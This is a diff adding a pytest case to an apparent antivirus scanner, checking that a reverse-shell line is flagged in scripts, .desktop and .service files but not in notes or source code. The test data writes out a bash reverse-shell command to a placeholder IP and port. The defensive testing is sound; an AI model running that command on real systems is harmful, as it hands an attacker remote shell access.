@@ -20,6 +20,7 @@ import pytest
 
 from aegis.core.scanner import CancellationToken, ScanResult, Scanner
 from aegis.core.signatures import SignatureDB
+from aegis.intel.baseline import ensure_baseline
 from aegis.models import (
     DetectionLayer,
     Indicator,
@@ -111,6 +112,22 @@ def test_byte_pattern_match(scanner: Scanner, samples) -> None:
     assert detection.threat_name == "Sim.Marker.Pattern"
     assert detection.indicator is not None
     assert "64" in detection.detail, "offset trafienia musi być w opisie"
+
+
+@pytest.mark.parametrize(
+    "name, runs",
+    [("skrypt.sh", True), ("Faktura.desktop", True), ("aktualizacja.service", True),
+     ("notatki.md", False), ("reguly.py", False)],
+)
+def test_a_starter_or_a_service_is_a_command_like_any_script(
+    scanner: Scanner, db, tmp_path, name, runs
+) -> None:
+    """Notes and source code, on the other hand, may be about such a command.  Those of every
+    antivirus are, and ours is no exception."""
+    ensure_baseline(db)
+    (tmp_path / name).write_text("Exec=bash -c 'bash -i >& /dev/tcp/192.0.2.1/4444 0>&1'\n")
+    found = [d.threat_name for d in scanner.scan_file(tmp_path / name).detections if d.rule == "pattern_match"]
+    assert found == (["Generic.Script.ReverseShell"] if runs else [])
 
 
 def test_benign_file_is_clean(scanner: Scanner, samples) -> None:
